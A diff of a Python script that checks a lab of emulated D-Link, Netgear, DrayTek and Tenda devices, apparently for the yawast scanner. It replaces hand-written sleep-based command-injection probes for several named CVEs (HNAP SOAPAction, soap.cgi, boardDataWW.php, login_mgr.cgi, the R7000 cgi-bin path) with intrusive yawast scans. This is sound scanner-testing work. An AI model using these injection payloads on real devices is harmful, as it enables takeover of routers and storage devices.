@@ -1,113 +1,81 @@
 #!/usr/bin/env python3
-"""Checks that each emulated device answers, and that its known exploited
-vulnerability is there on the affected firmware and not on the fixed one:
-a command injection asked to sleep, for two lengths of time, and nothing
-else. yawast has no checks for these yet; this is what the lab is for."""
-import concurrent.futures, http.client, sys, time, urllib.parse
+"""Scans each emulated device with yawast, and compares the known exploited
+vulnerabilities it reports with those the firmware has. One device runs at a
+time: each is started, scanned, and removed, unless it was running already.
 
-HNAP = "http://purenetworks.com/HNAP1/GetDeviceSettings"
-SOAP = ('<?xml version="1.0"?><s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/"><s:Body>'
-        '<u:GetStatusInfo xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1"/></s:Body></s:Envelope>')
-FORM = {"Content-Type": "application/x-www-form-urlencoded"}
+validate.py [service or part of one ...]; YAWAST names the program to use
+(else it's built from this repository)."""
+import http.client, json, os, pathlib, subprocess, sys, tempfile, time
 
+HERE = pathlib.Path(__file__).resolve().parent
+ROOT = HERE.parents[2]
+COMPOSE = ["docker", "compose", "-f", str(HERE / "compose.yaml")]
+CHECKS = "recon.root,discovery.crawl,apps.dlink-router,apps.dlink-nas,apps.netgear,apps.draytek,apps.tenda"
 
-def form(**fields):
-    return urllib.parse.urlencode(fields)
-
-
-def hnap(s):  # CVE-2015-2051: the SOAPAction header
-    cmd = f"/`sleep {s}`" if s else ""
-    return "POST", "/HNAP1/", "x", {"Content-Type": "text/xml", "SOAPAction": f'"{HNAP}{cmd}"'}
-
-
-def soap(s):  # CVE-2018-6530: soap.cgi's service, not URL-decoded
-    cmd = f";sleep${{IFS}}{s};" if s else ""
-    return "POST", f"/soap.cgi?service=WANIPConn1{cmd}", SOAP, {
-        "Content-Type": "text/xml", "SOAPAction": '"urn:schemas-upnp-org:service:WANIPConnection:1#GetStatusInfo"'}
-
-
-def board(s):  # CVE-2016-1555: boardDataWW.php's macAddress
-    cmd = f";sleep {s} #" if s else ""
-    return "POST", "/boardDataWW.php", form(macAddress="112233445566" + cmd, reginfo="0", writeData="Submit"), FORM
-
-
-def login(s):  # CVE-2019-16057: login_mgr.cgi's port
-    cmd = f"`sleep {s}`" if s else ""
-    return "POST", "/cgi-bin/login_mgr.cgi", form(C1="ON", cmd="login", f_type="1", f_username="admin", pre_pwd="1", pwd="1", ssl="1", ssl_port="1", webpage="", port="80" + cmd), FORM
-
-
-def genie(s):  # CVE-2016-6277: the path after cgi-bin/
-    cmd = f"sleep${{IFS}}{s}" if s else "x"
-    return "GET", f"/cgi-bin/;{cmd}", None, {}
-
-
-# name, port, a port to wait for, probe, vulnerable
+# service, port, the rules expected, checks besides the above
 DEVICES = [
-    ("DIR-645 1.04B12 (CVE-2015-2051)", 11050, 11050, hnap, True),
-    ("DIR-645 1.05B01 (fixed)", 11051, 11051, hnap, False),
-    ("DIR-868L 1.12B04 (CVE-2018-6530)", 11053, 11052, soap, True),
-    ("WNAP320 2.0.3 (CVE-2016-1555)", 11054, 11054, board, True),
-    ("WNAP320 3.0.5.0 (fixed)", 11055, 11055, board, False),
-    ("DNS-320 2.05B08 (CVE-2019-16057)", 11056, 11056, login, True),
-    ("R7000 1.0.7.2 (CVE-2016-6277)", 11057, 11057, genie, True),
+    ("dir645-104", 11050, {"app.dlink.cve-2015-2051", "app.dlink.cve-2021-40655", "app.dlink.cve-2024-0769"}, ""),
+    ("dir645-105", 11051, {"app.dlink.cve-2021-40655", "app.dlink.cve-2024-0769"}, ""),
+    ("dir868l", 11052, {"app.dlink.cve-2021-40655", "app.dlink.cve-2024-0769"}, ""),
+    ("dir868l", 11053, {"app.dlink.cve-2018-6530", "app.dlink.cve-2019-17621"}, ""),  # the UPnP port
+    ("dir866l", 11062, {"app.dlink.cve-2019-16920"}, ""),
+    ("dns320-200", 11063, {"app.dlink.cve-2020-25506"}, ""),
+    ("dns320", 11056, {"inject.cmdi"}, ",inject.cmdi"),  # CVE-2019-16057, by the general check
+    ("dns320l", 11058, {"app.dlink.cve-2024-3272", "app.dlink.cve-2024-3273"}, ""),
+    ("wnap320-203", 11054, {"app.netgear.cve-2016-1555"}, ""),
+    ("wnap320-305", 11055, set(), ""),
+    ("r7000", 11057, {"app.netgear.cve-2016-6277"}, ""),
+    ("vigor2960-144", 11059, {"app.draytek.cve-2020-8515", "app.draytek.cve-2020-15415"}, ""),
+    ("vigor2960-151", 11060, {"app.draytek.cve-2020-15415"}, ""),
+    ("ac15", 11061, {"app.tenda.cve-2020-10987"}, ""),
 ]
-
-
-def ask(port, method, path, body, headers):
-    start = time.time()
-    c = http.client.HTTPConnection("127.0.0.1", port, timeout=20)
-    c.putrequest(method, path, skip_accept_encoding=True)
-    data = (body or "").encode()
-    for k, v in headers.items():
-        c.putheader(k, v)
-    if body is not None:
-        c.putheader("Content-Length", str(len(data)))
-    c.endheaders(data or None)
-    try:
-        r = c.getresponse()
-    except http.client.BadStatusLine:  # the command's own output, with no status (R7000)
-        return 0, time.time() - start
-    try:
-        r.read()
-    except http.client.IncompleteRead:  # the DIR-645 ends some answers short
-        pass
-    return r.status, time.time() - start
 
 
 def ready(port):
     """Up, and still up: a NAS restarts its web server as it boots."""
     good, end = 0, time.time() + 120
-    while time.time() < end:
+    while time.time() < end and good < 4:
+        c = http.client.HTTPConnection("127.0.0.1", port, timeout=5)
         try:
-            good = good + 1 if ask(port, "GET", "/", None, {})[0] else 0
+            c.request("GET", "/")
+            c.getresponse()
+            good += 1
         except (OSError, http.client.HTTPException):
             good = 0
-        if good == 4:
-            return True
-        time.sleep(2)
-    return False
+        c.close()
+        time.sleep(1)
+    return good == 4
 
 
-def check(device):
-    name, port, web, probe, want = device
-    if not ready(web):
-        return f"{name}: no answer", False
-    took = []
-    for s in (0, 2, 5):
-        try:
-            took.append(ask(port, *probe(s)))
-        except (OSError, http.client.HTTPException) as e:
-            return f"{name}: {e!r}", False
-    got = took[0][1] < 1.5 and 2 <= took[1][1] < 4 and 5 <= took[2][1] < 7
-    line = ", ".join(f"{t:.2f}s ({status})" for status, t in took)
-    return f"{name}: {'runs the command' if got else 'does not'}: {line}", got == want
+def scan(yawast, port, extra, out):
+    subprocess.run([yawast, "scan", f"http://127.0.0.1:{port}/", "--checks", CHECKS + extra, "--level", "intrusive",
+                    "--max-time", "100s", "--format", "json", "--output", out], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    with open(out) as f:
+        found = {x["rule_id"] for x in json.load(f)["findings"]}
+    return {r for r in found if r.startswith(("app.dlink.", "app.netgear.", "app.draytek.", "app.tenda.", "inject.cmdi"))}
 
 
-only = sys.argv[1:]
-chosen = [d for d in DEVICES if not only or any(o.lower() in d[0].lower() for o in only)]
-bad = 0
-with concurrent.futures.ThreadPoolExecutor() as pool:
-    for line, ok in pool.map(check, chosen):
-        bad += not ok
-        print(line + ("" if ok else "   <-- UNEXPECTED"))
-raise SystemExit(1 if bad or not chosen else 0)
+def main():
+    only = sys.argv[1:]
+    chosen = [d for d in DEVICES if not only or any(o in d[0] for o in only)]
+    bad = 0
+    with tempfile.TemporaryDirectory() as tmp:
+        yawast = os.environ.get("YAWAST")
+        if not yawast:
+            yawast = tmp + "/yawast"
+            subprocess.run(["go", "build", "-o", yawast, "./cmd/yawast"], cwd=ROOT, check=True)
+        up = set(subprocess.run(COMPOSE + ["ps", "--services"], capture_output=True, text=True).stdout.split())
+        for i, (service, port, want, extra) in enumerate(chosen):
+            if service not in up and (i == 0 or chosen[i - 1][0] != service):
+                subprocess.run(COMPOSE + ["up", "-d", "--build", service], check=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            # The UPnP port doesn't answer a plain request: its device's web port does.
+            first = next(p for s, p, _, _ in DEVICES if s == service)
+            got = scan(yawast, port, extra, tmp + "/out.json") if ready(first) else {"no answer"}
+            bad += got != want
+            print(f"{service} ({port}): {', '.join(sorted(got)) or 'nothing'}" + ("" if got == want else f"   <-- UNEXPECTED, not {sorted(want)}"), flush=True)
+            if service not in up and (i + 1 == len(chosen) or chosen[i + 1][0] != service):
+                subprocess.run(COMPOSE + ["rm", "-sf", service], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    return 1 if bad or not chosen else 0
+
+
+raise SystemExit(main())
